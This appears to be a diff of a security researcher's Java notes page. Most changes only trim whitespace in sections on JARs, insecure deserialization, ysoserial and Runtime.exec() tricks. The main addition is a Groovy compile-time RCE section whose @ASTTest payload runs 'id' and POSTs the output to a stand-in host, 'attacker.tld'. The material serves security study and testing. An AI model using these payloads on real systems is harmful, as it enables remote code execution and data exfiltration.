@@ -42,7 +42,7 @@ Or compile it to bytecode, and run it later:
 </strong>Hello, World!
 </code></pre>
 
-Lastly, you can bundle the `.class` files into a JAR with some information like the **entry point**. This requires a `Manifest.txt` file with a `Main-Class` key set to the main class. This class needs to have the `main()` function we defined with its exact function signature.&#x20;
+Lastly, you can bundle the `.class` files into a JAR with some information like the **entry point**. This requires a `Manifest.txt` file with a `Main-Class` key set to the main class. This class needs to have the `main()` function we defined with its exact function signature.
 
 {% code title="Manifest.txt" %}
 ```yaml
@@ -50,7 +50,7 @@ Main-Class: HelloWorld
 ```
 {% endcode %}
 
-In the above file, the extra _newline at the end_ is important for some reason, don't forget it! \
+In the above file, the extra _newline at the end_ is important for some reason, don't forget it!\
 Afterward, you can bundle the files into a `.jar` ([source](https://docs.oracle.com/javase/tutorial/deployment/jar/appman.html)):
 
 <pre class="language-shell-session"><code class="lang-shell-session"><strong>$ jar cfm HelloWorld.jar Manifest.txt HelloWorld.class 
@@ -60,7 +60,7 @@ Afterward, you can bundle the files into a `.jar` ([source](https://docs.oracle.
 
 ### Libraries
 
-Any programming language is made powerful by libraries. For Java, there are multiple build tools you can choose from for large projects, like Maven or Gradle. For a simple case, however, we can do this manually just using `java` commands.&#x20;
+Any programming language is made powerful by libraries. For Java, there are multiple build tools you can choose from for large projects, like Maven or Gradle. For a simple case, however, we can do this manually just using `java` commands.
 
 We'll start by finding a library JAR we want to use. We'll take [jackson-databind](https://mvnrepository.com/artifact/com.fasterxml.jackson.core/jackson-databind) as an example that we can find on the [mvnrepository](https://mvnrepository.com/) site. After choosing a specific version, we find a button to download the `.jar` file\`: ![](<../.gitbook/assets/image (48).png>). This file will need to be included along with your source code. We'll put it in a `lib/` folder next to the source code:
 
@@ -109,7 +109,7 @@ Math.abs(Integer.MIN_VALUE)  // -2147483648
 Great simple introduction to the idea of Insecure Deserialization in Java
 {% endembed %}
 
-The `ObjectOutputStream.writeObject()` method can serialize an instance of an Object (that implements `Serializable`) into binary data (`ByteArrayOutputStream`). This can then be sent to any other system, which can reconstruct the Object by calling the `ObjectInputStream.readObject()` method on the binary data (`ByteArrayInputStream`).&#x20;
+The `ObjectOutputStream.writeObject()` method can serialize an instance of an Object (that implements `Serializable`) into binary data (`ByteArrayOutputStream`). This can then be sent to any other system, which can reconstruct the Object by calling the `ObjectInputStream.readObject()` method on the binary data (`ByteArrayInputStream`).
 
 Here is an example:
 
@@ -152,7 +152,7 @@ class Data implements Serializable {
 }
 </code></pre>
 
-While this is useful and easy to implement, its flexibility has some security risks. The risk is an attacker passing serialized data to a deserializer with **different types** than the original type, or altering the data to make it malicious. In the above example, it expects to deserialize a `Data` Object, but the byte array can hold any type to deserialize into.&#x20;
+While this is useful and easy to implement, its flexibility has some security risks. The risk is an attacker passing serialized data to a deserializer with **different types** than the original type, or altering the data to make it malicious. In the above example, it expects to deserialize a `Data` Object, but the byte array can hold any type to deserialize into.
 
 After being deserialized, it would obviously not pass as a valid `Data` Object, and not have a `.name` attribute for example. But some code that still executes is the _custom_ code that parses the byte array into an instance, which might still contain sensitive actions that you can perform at will:
 
@@ -190,7 +190,7 @@ class Generate {
 }
 ```
 
-When the target deserializes the payload, the `command` attribute will be set and the `exec()` command in `readObject()` will be executed, launching a calculator on Windows.&#x20;
+When the target deserializes the payload, the `command` attribute will be set and the `exec()` command in `readObject()` will be executed, launching a calculator on Windows.
 
 While this example was very clear, most real-world exploits use multiple **chained** gadgets to eventually reach a sensitive function with user input. This is possible because attributes can be Objects as well, and their attributes can be more Objects, etc. Creating such a payload is very similar to the example above but just requires more `new` objects in arguments like this:
 
@@ -200,13 +200,13 @@ EvilUncle instance = new EvilUncle(new EvilParent(new EvilChild("calc.exe")));
 
 ### ysoserial
 
-Instead of searching and creating new gadget chains for every deserialization issue you find, often well-known chains in libraries used in many projects can be enough.&#x20;
+Instead of searching and creating new gadget chains for every deserialization issue you find, often well-known chains in libraries used in many projects can be enough.
 
 {% embed url="https://github.com/frohoff/ysoserial/tree/master" %}
 Tool for generating Java Insecure Deserialization payload using well-known chains
 {% endembed %}
 
-The `ysoserial` tool contains a [collection of payloads](https://github.com/frohoff/ysoserial/tree/master/src/main/java/ysoserial/payloads) that work on different versions and libraries. Depending on which your target uses, any of these can be a quick win.&#x20;
+The `ysoserial` tool contains a [collection of payloads](https://github.com/frohoff/ysoserial/tree/master/src/main/java/ysoserial/payloads) that work on different versions and libraries. Depending on which your target uses, any of these can be a quick win.
 
 <pre class="language-shell-session"><code class="lang-shell-session"><strong>$ java -jar ysoserial.jar
 </strong>
@@ -257,7 +257,7 @@ Use a payload by choosing the name as the first argument, and a fitting command 
 </code></pre>
 
 {% hint style="warning" %}
-If you are receiving `InaccessibleObjectException` or `IllegalAccessError`, this is because _Java >12_ does not allow the way ysoserial accesses classes. \
+If you are receiving `InaccessibleObjectException` or `IllegalAccessError`, this is because _Java >12_ does not allow the way ysoserial accesses classes.\
 The `--illegal-access=permit` argument can be added to fix it, but after _Java 17_ even this is not allowed. From there, explicit `--add-opens` arguments need to be added which [this gist](https://gist.github.com/JorianWoltjer/5210e99c13189446ece5ffe3e9fe3d90) can do for you.
 
 Often the **easiest** **fix** however is to simply generate payloads with an **older Java version**.
@@ -273,9 +273,9 @@ docker run --rm frohoff/ysoserial URLDNS "https://example.com"
 
 ### DNS Probe using `java.net`
 
-A useful payload for **confirming** an insecure deserialization vulnerability is [`URLDNS`](https://github.com/frohoff/ysoserial/blob/master/src/main/java/ysoserial/payloads/URLDNS.java) in ysoserial. This has **no dependencies** and performs a DNS lookup of a URL you provide.&#x20;
+A useful payload for **confirming** an insecure deserialization vulnerability is [`URLDNS`](https://github.com/frohoff/ysoserial/blob/master/src/main/java/ysoserial/payloads/URLDNS.java) in ysoserial. This has **no dependencies** and performs a DNS lookup of a URL you provide.
 
-For a full explanation, see [this page](https://book.hacktricks.xyz/pentesting-web/deserialization/java-dns-deserialization-and-gadgetprobe). The summary is that the `java.net.URL` class has a `.hashCode()` method that resolves the given URL and this method is automatically called when it is put into a `java.util.HashMap`.&#x20;
+For a full explanation, see [this page](https://book.hacktricks.xyz/pentesting-web/deserialization/java-dns-deserialization-and-gadgetprobe). The summary is that the `java.net.URL` class has a `.hashCode()` method that resolves the given URL and this method is automatically called when it is put into a `java.util.HashMap`.
 
 Start a DNS listener using Burp Suite Professional, or using [`interactsh`](https://github.com/projectdiscovery/interactsh). Then generate the payload to execute on your target:
 
@@ -298,14 +298,14 @@ For a proof-of-concept, executing a simple program like `calc.exe` on Windows ma
 Runtime.getRuntime().exec("id > /tmp/pwned")
 ```
 
-It does not write to `/tmp/pwned`, but instead, runs `id` with the arguments  `'>'` and `'/tmp/pwned'`:
+It does not write to `/tmp/pwned`, but instead, runs `id` with the arguments `'>'` and `'/tmp/pwned'`:
 
 <pre class="language-shell-session"><code class="lang-shell-session"><strong>$ id '>' '/tmp/pwned'
 </strong>id: extra operand ‘/tmp/pwned’
 Try 'id --help' for more information.
 </code></pre>
 
-For a reverse shell or more complicated proof-of-concept, you can circumvent this using a few different tricks. \
+For a reverse shell or more complicated proof-of-concept, you can circumvent this using a few different tricks.\
 [The first](https://codewhitesec.blogspot.com/2015/03/sh-or-getting-shell-environment-from.html) uses `$@` together with piping into `|sh` to re-enable the use of these symbols, as a string is directly put into the STDIN of `sh`. The following payload would work:
 
 ```java
@@ -318,11 +318,44 @@ Some more tricks include using `bash` with Base64 and the `{,}` syntax, or using
 Payload Generator for `sh`, `bash`, PowerShell, Python and Perl tricks for `Runtime.exec()`
 {% endembed %}
 
+## Groovy
+
+Groovy is commonly embedded into Java applications as a scripting language to end users.
+
+### Compile-Time RCE
+
+Using Groovy annotations, it is possible to execute code at compile-time, just from running `groovyc` on it. This can be catastrophic if a low-privilege user can only check the syntax, for example, not intended to actually ever run. Or when one (privileged) container compiles the code and another (sandboxed) container runs it.
+
+This writeup shows a real life example:
+
+{% embed url="https://slcyber.io/research-center/breaking-oracles-identity-manager-pre-auth-rce/" %}
+Describing a compile-time RCE exploit
+{% endembed %}
+
+<pre class="language-groovy" data-overflow="wrap"><code class="lang-groovy">import groovy.transform.ASTTest
+import org.codehaus.groovy.control.CompilePhase
+
+class Demo {
+    @ASTTest(phase = CompilePhase.SEMANTIC_ANALYSIS, value = {
+        try {
+<strong>            def user = "id".execute().text.trim()
+</strong><strong>            def connection = new URL("https://attacker.tld").openConnection()
+</strong>            connection.setRequestMethod("POST")
+            connection.doOutput = true
+            connection.setRequestProperty("Content-Type", "text/plain")
+            connection.outputStream.withWriter { it &#x3C;&#x3C; user }
+            connection.inputStream.text
+        } catch (Exception e) {}
+    })
+    static void main(String[] args) {}
+}
+</code></pre>
+
 ## Debugging
 
 For inspecting and debugging Java code, you'll get the best experience with [IntelliJ](https://www.jetbrains.com/idea/download/#community-edition) IDEA (Community Edition). Open the folder containing the project in it, and wait for it to _import_ and _index_ the project. This already allows you to `Ctrl+Click` into function calls and libraries which is great for static analysis.
 
-To debug a Java application running in a Docker container, the [Docker Plugin](https://plugins.jetbrains.com/plugin/7724-docker) is required. Inside IntelliJ, edit the configurations on the top-right or use `Ctrl+Shift+A` and choose _Edit Configuration..._. Click the `+` and select _Docker Compose_. \
+To debug a Java application running in a Docker container, the [Docker Plugin](https://plugins.jetbrains.com/plugin/7724-docker) is required. Inside IntelliJ, edit the configurations on the top-right or use `Ctrl+Shift+A` and choose _Edit Configuration..._. Click the `+` and select _Docker Compose_.\
 This will create a **new configuration** where you can first select a _Compose file_ where you should browse to find the `docker-compose.yml` file. Then choose the service, such as `web`, and modify the options to include _Build_ -> _Always (`--build`)_, which causes the container to be rebuilt with new changes every time you run it.\
 At this point you can test if it works by pressing the _Run_ button, the configuration should look something like this:
 
